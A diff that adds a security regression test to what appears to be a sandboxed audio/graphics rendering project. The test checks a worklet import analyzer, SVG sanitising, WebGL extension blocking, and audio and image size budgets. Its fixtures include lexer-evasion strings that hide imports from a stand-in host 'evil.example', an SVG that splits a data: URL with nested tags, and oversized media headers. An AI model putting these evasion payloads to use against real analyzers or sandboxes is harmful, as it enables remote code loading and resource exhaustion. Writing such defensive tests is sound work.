@@ -8947,3 +8947,305 @@ test("Pass 35: worklet for-header/await-using lexer, MP4 non-soun hdlr audio pro
     else process.env.DITTO_ROUTER_BASE = savedRouterBase;
   }
 });
+
+test("Pass 36: worklet chained-ambiguous/multiline-init lexer, storageBuckets block, SVG <style> nested tag, WebGL2 PLS block, <picture><source> decode, 32-bit FLAC, QuickTime stsd v2, Superdough VowelNode/FeedbackDelayNode isolation, and Ditto endpoint origin binding", async () => {
+  // 1. Worklet analyzer detects chained ambiguous newline `/` and multiline `var`/`let` initializer continuations.
+  const analyze = createWorkletModuleAnalyzer();
+  const chainedPayloads = [
+    `let a = f\n(1), b\n/\`/; let c = f\n(1), d\n/'/; import "https://evil.example/pwn.js"; //'\n//\``,
+    `let a = f\n[0], b\n/\`/; let c = f\n[0], d\n/'/; import "https://evil.example/bracket.js"; //'\n//\``,
+    "let a = f\n`x`, b\n/'/; let c = f\n`x`, d\n/\"/; import \"https://evil.example/tpl.js\"; //\"\n//'",
+    `let a = f\n+ y, b\n/\`/; let c = f\n- y, d\n/'/; import "https://evil.example/arith.js"; //'\n//\``,
+    `let a = f\n(1), b\n/\`/; let c = f\n(1), d\n/'/; export * from "https://evil.example/reexport.js"; //'\n//\``,
+  ];
+  for (const src of chainedPayloads) {
+    let detected = false;
+    try {
+      const res = analyze(src);
+      assert.ok(
+        res.specifiers.some((s) => s.value.startsWith("https://evil.example/")),
+        `worklet analyzer must detect hidden static import/export in chained multiline-init payload: ${src}`,
+      );
+      detected = true;
+    } catch (err) {
+      assert.match((err as Error).message, /ambiguous|import|worklet/i);
+      detected = true;
+    }
+    assert.equal(detected, true);
+  }
+  const chainedDynamic = `let a = f\n(1), b\n/\`/; let c = f\n(1), d\n/'/; import("https://evil.example/dyn.js"); //'\n//\``;
+  assert.throws(() => analyze(chainedDynamic), /dynamic import|ambiguous/i);
+
+  // 2. navigator.storageBuckets and StorageBucket* globals are blocked in frame-sandbox.ts (shared with cli/browser.ts).
+  assert.ok(BLOCKED_NAVIGATOR_GETTERS.includes("storageBuckets"), "storageBuckets must be blocked on Navigator.prototype");
+  assert.ok(DEFAULT_BLOCKED_GLOBALS.includes("StorageBucketManager"), "StorageBucketManager must be blocked");
+  assert.ok(DEFAULT_BLOCKED_GLOBALS.includes("StorageBucket"), "StorageBucket must be blocked");
+
+  // 3. SVG <style> nested XML element splitting `data:` must be rejected fail-closed.
+  const svgNestedStyle = `<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><style>svg{background-image:url("da<x/>ta:image/png;base64,iVBORw0KGgo=")}</style></svg>`;
+  const svgNestedRes = inspectSvgPayload(new TextEncoder().encode(svgNestedStyle), "image/svg+xml");
+  assert.equal(svgNestedRes.ok, false, "SVG <style> containing nested XML markup must be rejected");
+  const svgPrefixNestedStyle = `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:style>svg{background:url("da<a/>ta:image/png;base64,AA==")}</s:style></svg>`;
+  assert.equal(
+    inspectSvgPayload(new TextEncoder().encode(svgPrefixNestedStyle), "image/svg+xml").ok,
+    false,
+    "namespaced <s:style> containing nested XML markup must be rejected",
+  );
+  const svgCleanStyle = `<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><style><![CDATA[rect{fill:#fff}]]></style><rect width="10" height="10"/></svg>`;
+  assert.equal(inspectSvgPayload(new TextEncoder().encode(svgCleanStyle), "image/svg+xml").ok, true, "clean SVG <style> with CDATA remains allowed");
+
+  // 4. WebGL2 WEBGL_shader_pixel_local_storage is blocked, and HTMLImageElement.decode inspects <picture><source srcset>.
+  const graphicsScript = `
+    import assert from "node:assert/strict";
+    // Build a minimal 6000x6000 PNG header served by fetch for the <picture><source> candidate
+    // BEFORE importing graphics-budget.ts so module-load _fetch captures the mock.
+    const hugePng = new Uint8Array(24);
+    hugePng.set([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0x00, 0x00, 0x00, 0x0d, 0x49, 0x48, 0x44, 0x52], 0);
+    new DataView(hugePng.buffer).setUint32(16, 6000, false);
+    new DataView(hugePng.buffer).setUint32(20, 6000, false);
+    globalThis.fetch = async () => new Response(hugePng, { status: 200, headers: { "content-type": "image/png" } });
+    const { installGraphicsAllocationGuards } = await import("./shared/graphics-budget.ts");
+    class FakeWebGL2 {
+      getExtension(name) { return { name }; }
+      createTexture() { return {}; }
+      deleteTexture() {}
+      createBuffer() { return {}; }
+      deleteBuffer() {}
+      createRenderbuffer() { return {}; }
+      deleteRenderbuffer() {}
+      createFramebuffer() { return {}; }
+      deleteFramebuffer() {}
+      createVertexArray() { return {}; }
+      deleteVertexArray() {}
+      createTransformFeedback() { return {}; }
+      deleteTransformFeedback() {}
+      getParameter() { return null; }
+      isTransformFeedback() { return false; }
+    }
+    globalThis.WebGL2RenderingContext = FakeWebGL2;
+    class FakeNode {
+      constructor(nodeType) { this._nodeType = nodeType; this._parentElement = null; this._firstChild = null; this._nextSibling = null; this._baseURI = "https://example.test/"; }
+      get nodeType() { return this._nodeType; }
+      get parentElement() { return this._parentElement; }
+      get firstChild() { return this._firstChild; }
+      get nextSibling() { return this._nextSibling; }
+      get baseURI() { return this._baseURI; }
+    }
+    class FakeElement extends FakeNode {
+      constructor(localName) { super(1); this._localName = localName; this._attrs = new Map(); }
+      get localName() { return this._localName; }
+      getAttribute(name) { return this._attrs.get(name) ?? null; }
+    }
+    class FakeSource extends FakeElement {
+      constructor() { super("source"); this._srcset = ""; this._src = ""; }
+      get srcset() { return this._srcset; }
+      set srcset(v) { this._srcset = String(v); }
+      get src() { return this._src; }
+      set src(v) { this._src = String(v); }
+    }
+    let nativeDecodeCalls = 0;
+    class FakeImage extends FakeElement {
+      constructor() { super("img"); this._src = ""; this._currentSrc = ""; this._srcset = ""; this._complete = false; }
+      get src() { return this._src; }
+      set src(v) { this._src = String(v); }
+      get currentSrc() { return this._currentSrc; }
+      get srcset() { return this._srcset; }
+      set srcset(v) { this._srcset = String(v); }
+      get complete() { return this._complete; }
+      get naturalWidth() { return 0; }
+      get naturalHeight() { return 0; }
+      async decode() { nativeDecodeCalls++; }
+    }
+    globalThis.Node = FakeNode;
+    globalThis.Element = FakeElement;
+    globalThis.HTMLSourceElement = FakeSource;
+    globalThis.HTMLImageElement = FakeImage;
+    installGraphicsAllocationGuards();
+    const gl = new FakeWebGL2();
+    assert.equal(gl.getExtension("WEBGL_shader_pixel_local_storage"), null, "WEBGL_shader_pixel_local_storage must be blocked");
+    assert.equal(gl.getExtension("webgl_shader_pixel_local_storage"), null, "lowercase webgl_shader_pixel_local_storage must be blocked");
+    assert.notEqual(gl.getExtension("EXT_color_buffer_float"), null, "other benign WebGL2 extensions stay allowed");
+    const pic = new FakeElement("picture");
+    const srcEl = new FakeSource();
+    srcEl.srcset = "https://example.test/bomb-6000x6000.png";
+    const img = new FakeImage();
+    srcEl._parentElement = pic;
+    img._parentElement = pic;
+    pic._firstChild = srcEl;
+    srcEl._nextSibling = img;
+    await assert.rejects(() => img.decode(), /maximum rasterization area|exceeds/i);
+    assert.equal(nativeDecodeCalls, 0, "native img.decode() must never run when <picture><source srcset> fails pre-decode header check");
+    console.log("GRAPHICS_PASS36_OK");
+  `;
+  const gRun = spawnSync(process.execPath, ["--input-type=module", "-e", graphicsScript], { encoding: "utf8", timeout: 15_000 });
+  assert.equal(gRun.status, 0, `Pass 36 graphics child test failed:\n${gRun.stderr}`);
+  assert.match(gRun.stdout, /GRAPHICS_PASS36_OK/);
+
+  // 5. 32-bit FLAC (ssCode === 7, RFC 9639) with STREAMINFO totalSamples=0 must be scanned and bounded.
+  const flacCrc8 = (data: Uint8Array, start: number, end: number): number => {
+    let crc = 0;
+    for (let i = start; i < end; i++) {
+      crc ^= data[i];
+      for (let bit = 0; bit < 8; bit++) {
+        crc = (crc & 0x80) !== 0 ? ((crc << 1) ^ 0x07) & 0xff : (crc << 1) & 0xff;
+      }
+    }
+    return crc;
+  };
+  const makeFlac32BitStream = (frameCount: number): Uint8Array => {
+    // 4-byte "fLaC" + 4-byte LAST STREAMINFO header (len=34) + 34-byte STREAMINFO (totalSamples=0, 8ch, 8000 Hz)
+    // + frameCount valid 32-bit FLAC frame headers (bsCode=5 -> 4608 samples, srCode=4 -> 8000 Hz, chCode=7 -> 8 ch, ssCode=7 -> 32-bit).
+    const frameSize = 8;
+    const out = new Uint8Array(42 + frameCount * frameSize);
+    out.set([0x66, 0x4c, 0x61, 0x43, 0x80, 0x00, 0x00, 0x22], 0);
+    // STREAMINFO bytes 10..17: 20-bit sr=8000 (0x01f40), 3-bit ch-1=7, 5-bit bps-1=31, 36-bit totalSamples=0
+    out[18] = 0x01;
+    out[19] = 0xf4;
+    out[20] = 0x0f;
+    out[21] = 0xf0;
+    for (let f = 0; f < frameCount; f++) {
+      const off = 42 + f * frameSize;
+      out[off] = 0xff;
+      out[off + 1] = 0xf8;
+      out[off + 2] = 0x54; // bsCode=5 (4608), srCode=4 (8000 Hz)
+      out[off + 3] = 0x7e; // chCode=7 (8 ch), ssCode=7 (32-bit), reserved=0
+      out[off + 4] = f & 0x7f; // 1-byte UTF-8 frame number
+      out[off + 5] = flacCrc8(out, off, off + 5);
+    }
+    return out;
+  };
+  const flac32Est = estimateEncodedAudioSamples(makeFlac32BitStream(200), 10_000_000, 48_000);
+  // Each 8 kHz 8-ch 4608-sample frame resamples to 48 kHz as 4608 * 8 * 6 = 221,184 samples -> 200 frames = 44.2M > 10M.
+  assert.equal(flac32Est.ok, false, "32-bit FLAC (ssCode=7) frames with STREAMINFO totalSamples=0 must be accounted and rejected past budget");
+
+  // 6. QuickTime stsd v2 reads float64 audioSampleRate at +40 and uint32 numAudioChannels at +48 (not +36/+44).
+  const box = (type: string, body: Uint8Array): Uint8Array => {
+    const res = new Uint8Array(8 + body.length);
+    new DataView(res.buffer).setUint32(0, res.length, false);
+    for (let i = 0; i < 4; i++) res[4 + i] = type.charCodeAt(i);
+    res.set(body, 8);
+    return res;
+  };
+  const concat = (...parts: Uint8Array[]): Uint8Array => {
+    const total = parts.reduce((s, p) => s + p.length, 0);
+    const out = new Uint8Array(total);
+    let o = 0;
+    for (const p of parts) {
+      out.set(p, o);
+      o += p.length;
+    }
+    return out;
+  };
+  const stsdV2Entry = new Uint8Array(72);
+  const stsdV2View = new DataView(stsdV2Entry.buffer);
+  stsdV2View.setUint32(0, 72, false);
+  stsdV2Entry.set([0x6c, 0x70, 0x63, 0x6d], 4); // "lpcm"
+  stsdV2View.setUint16(16, 2, false); // qtVer = 2
+  stsdV2View.setUint32(36, 0x40e77000, false); // spoofed sizeOfStructOnly = high 32 bits of 48000.0
+  stsdV2View.setFloat64(40, 3000, false); // real audioSampleRate = 3000 Hz (16x resample to 48 kHz)
+  stsdV2View.setUint32(48, 32, false); // real numAudioChannels = 32
+  stsdV2View.setUint32(52, 0x7f000000, false);
+  stsdV2View.setUint32(56, 8, false); // constBitsPerChannel = 8
+  stsdV2View.setUint32(60, 0x0c, false);
+  stsdV2View.setUint32(64, 32, false); // constBytesPerAudioPacket = 32
+  stsdV2View.setUint32(68, 1, false); // constLPCMFramesPerAudioPacket = 1
+  const stsdBody = concat(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), stsdV2Entry);
+  const stszBody = new Uint8Array(12);
+  new DataView(stszBody.buffer).setUint32(4, 1, false); // fixedSize = 1
+  new DataView(stszBody.buffer).setUint32(8, 62500, false); // count = 62500 frames -> 62500 * 32 ch * 16 = 32,000,000 samples
+  const hdlrBody = new Uint8Array(16);
+  hdlrBody.set([0x73, 0x6f, 0x75, 0x6e], 8); // "soun"
+  const qtMp4 = concat(
+    box("ftyp", new Uint8Array([0x71, 0x74, 0x20, 0x20, 0, 0, 0, 0])),
+    box("moov", box("trak", concat(box("mdia", concat(box("hdlr", hdlrBody), box("minf", box("stbl", concat(box("stsd", stsdBody), box("stsz", stszBody))))))))),
+  );
+  const qtEst = estimateEncodedAudioSamples(qtMp4, 31_999_999, 48_000);
+  assert.equal(qtEst.ok, false, "QuickTime stsd v2 with spoofed sizeOfStructOnly + 3000 Hz / 32 ch lpcm must be estimated at 32M samples and rejected");
+
+  // 7. Superdough createFeedbackDelay / createVowelFilter replacement prevents VowelNode/FeedbackDelayNode prototype & NativeDelayNode leaks.
+  const superdoughIsoScript = `
+    import assert from "node:assert/strict";
+    import { installAudioAllocationGuards, lockWebAudioPrototypes } from "./shared/audio-budget.ts";
+    class FakeAudioParam {
+      constructor() { this._v = 0; }
+      get value() { return this._v; }
+      set value(v) { this._v = v; }
+      setValueAtTime(v) { this._v = v; return this; }
+    }
+    class FakeAudioNode {
+      constructor(ctx) { this._ctx = ctx; }
+      get context() { return this._ctx; }
+      connect(dst) { return dst; }
+      disconnect() {}
+    }
+    class FakeGainNode extends FakeAudioNode {
+      constructor(ctx) { super(ctx); this.gain = new FakeAudioParam(); }
+    }
+    class FakeBiquadFilterNode extends FakeAudioNode {
+      constructor(ctx) { super(ctx); this._type = "lowpass"; this.Q = new FakeAudioParam(); this.frequency = new FakeAudioParam(); }
+      get type() { return this._type; }
+      set type(v) { this._type = v; }
+    }
+    class FakeDelayNode extends FakeAudioNode {
+      constructor(ctx, opts) { super(ctx); this.delayTime = new FakeAudioParam(); this._opts = opts; this.channelCount = 2; this.channelCountMode = "max"; }
+    }
+    class FakeBaseAudioContext {
+      constructor(sr = 48000) { this.sampleRate = sr; }
+      createDelay(mdt) { return new FakeDelayNode(this, { maxDelayTime: mdt }); }
+      createGain() { return new FakeGainNode(this); }
+      createBiquadFilter() { return new FakeBiquadFilterNode(this); }
+    }
+    globalThis.AudioParam = FakeAudioParam;
+    globalThis.AudioNode = FakeAudioNode;
+    globalThis.GainNode = FakeGainNode;
+    globalThis.BiquadFilterNode = FakeBiquadFilterNode;
+    globalThis.DelayNode = FakeDelayNode;
+    globalThis.BaseAudioContext = FakeBaseAudioContext;
+    // Simulate Superdough's pre-guard module-load prototype extensions.
+    class LegacyFeedbackDelayNode extends FakeDelayNode {}
+    class LegacyVowelNode extends FakeGainNode {}
+    FakeBaseAudioContext.prototype.createFeedbackDelay = function (w, t, fb) { return new LegacyFeedbackDelayNode(this); };
+    FakeBaseAudioContext.prototype.createVowelFilter = function (letter) { return new LegacyVowelNode(this); };
+
+    const budget = installAudioAllocationGuards({ maxSamples: 1_000_000 });
+    lockWebAudioPrototypes();
+    const ctx = new FakeBaseAudioContext(48000);
+    // Non-finite arguments must throw BEFORE reserving DelayNode budget.
+    assert.throws(() => ctx.createFeedbackDelay(Number.NaN, 0.25, 0.4), TypeError);
+    assert.equal(budget.liveSamples(), 0, "failed createFeedbackDelay must not leak delay budget");
+    // Omitted / partial arguments must use finite defaults cleanly.
+    const fdDefault = ctx.createFeedbackDelay();
+    assert.equal(fdDefault.delayTime.value, 0.25);
+    const fd = ctx.createFeedbackDelay(0.5, 0.25, 0.4);
+    assert.equal(Object.getPrototypeOf(fd), FakeDelayNode.prototype, "createFeedbackDelay must return plain DelayNode with sealed prototype");
+    assert.equal(Object.getPrototypeOf(fd).constructor, globalThis.DelayNode, "DelayNode prototype constructor must be CappedDelayNode, never raw NativeDelayNode");
+    assert.ok(budget.liveSamples() > 0, "createFeedbackDelay must bill DelayNode budget");
+    assert.throws(() => { Object.getPrototypeOf(fd).connect = () => {}; }, TypeError, "DelayNode.prototype.connect must reject tampering");
+    const vf = ctx.createVowelFilter("a");
+    assert.equal(Object.getPrototypeOf(vf), FakeGainNode.prototype, "createVowelFilter must return plain GainNode with sealed prototype");
+    assert.throws(() => { Object.getPrototypeOf(vf).connect = () => {}; }, TypeError, "GainNode.prototype.connect must reject tampering");
+    assert.throws(() => ctx.createVowelFilter("toString"), /unknown vowel/, "createVowelFilter must reject Object.prototype keys");
+    vf.disconnect();
+    assert.equal(vf.makeupGain, null);
+    console.log("SUPERDOUGH_AUDIO_PASS36_OK");
+  `;
+  const sdRun = spawnSync(process.execPath, ["--input-type=module", "-e", superdoughIsoScript], { encoding: "utf8", timeout: 15_000 });
+  assert.equal(sdRun.status, 0, `Pass 36 Superdough audio child test failed:\n${sdRun.stderr}`);
+  assert.match(sdRun.stdout, /SUPERDOUGH_AUDIO_PASS36_OK/);
+
+  // 8. electron/ditto.ts binds stored endpoint keys to their router and API origins.
+  const dittoSrc = readFileSync(resolve(process.cwd(), "electron", "ditto.ts"), "utf8");
+  assert.match(dittoSrc, /SECRET_ENDPOINT_API_ORIGIN/);
+  assert.match(dittoSrc, /SECRET_ENDPOINT_ROUTER_ORIGIN/);
+  assert.match(dittoSrc, /boundRouterOrigin === router\.origin/);
+  assert.match(dittoSrc, /Refusing to mint an endpoint key on a non-default Ditto API host/);
+  assert.match(dittoSrc, /storedApiOrigin && storedApiOrigin !== activeApiOrigin/);
+
+  // 9. cli/browser.ts initScript() blocks @import blob: in <style> and checks active ServiceWorker controller,
+  //    and cli/render-page/main.ts enables lockScopeGlobals: true.
+  const browserSrc = readFileSync(resolve(process.cwd(), "cli", "browser.ts"), "utf8");
+  assert.match(browserSrc, /@import with blob: URLs inside <style> is disabled/);
+  assert.match(browserSrc, /Active ServiceWorker controller detected/);
+  const renderPageSrc = readFileSync(resolve(process.cwd(), "cli", "render-page", "main.ts"), "utf8");
+  assert.match(renderPageSrc, /lockScopeGlobals:\s*true/);
+});
